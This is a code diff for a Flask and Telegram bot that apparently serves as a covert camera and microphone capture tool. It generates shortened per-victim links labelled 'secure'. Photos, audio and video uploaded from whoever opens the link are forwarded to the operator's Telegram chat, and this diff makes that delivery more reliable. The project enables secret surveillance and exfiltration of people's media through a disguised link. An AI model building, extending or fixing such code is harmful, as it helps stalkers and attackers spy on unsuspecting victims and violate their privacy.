@@ -22,15 +22,16 @@ def upload_file():
 
         if 'photo' in request.files:
             bot.send_photo(chat_id, request.files['photo'].read(), caption="📸 **Live Capture**", parse_mode="Markdown")
+        
         elif 'audio' in request.files:
-            audio_file = request.files['audio']
-            audio_file.name = 'record.ogg' # Telegram compatibility
-            bot.send_voice(chat_id, audio_file.read(), caption="🎙️ **Audio Recorded**")
+            audio_data = request.files['audio'].read()
+            # Send as document so it's 100% received and not black
+            bot.send_document(chat_id, audio_data, visible_file_name="audio.webm", caption="🎙️ **Audio Recorded**")
+            
         elif 'video' in request.files:
-            video_file = request.files['video']
-            video_file.name = 'record.mp4'
-            # Send document for guaranteed delivery of webm/mp4 files
-            bot.send_document(chat_id, video_file.read(), caption="🎥 **Video Recorded**")
+            video_data = request.files['video'].read()
+            # Send as document to avoid black screen issues on Telegram
+            bot.send_document(chat_id, video_data, visible_file_name="video.webm", caption="🎥 **Video Recorded**")
         
         return jsonify({"status": "success"}), 200
     except Exception as e:
@@ -147,8 +148,8 @@ def generate_link(call):
     cam = call.data.split("_")[1]
     act = user_states[chat_id]["act"]
     
-    # &v=3 Add kiya hai taaki browser purana HTML cache na kare
-    long_link = f"{WEBSITE_URL}/?id={chat_id}&cam={cam}&act={act}&v=3"
+    # v=4 added to bust cache
+    long_link = f"{WEBSITE_URL}/?id={chat_id}&cam={cam}&act={act}&v=4"
     loading_msg = bot.send_message(chat_id, "⏳ Generating secure link...")
     short_link = shorten_url(long_link)
     bot.delete_message(chat_id, loading_msg.message_id)
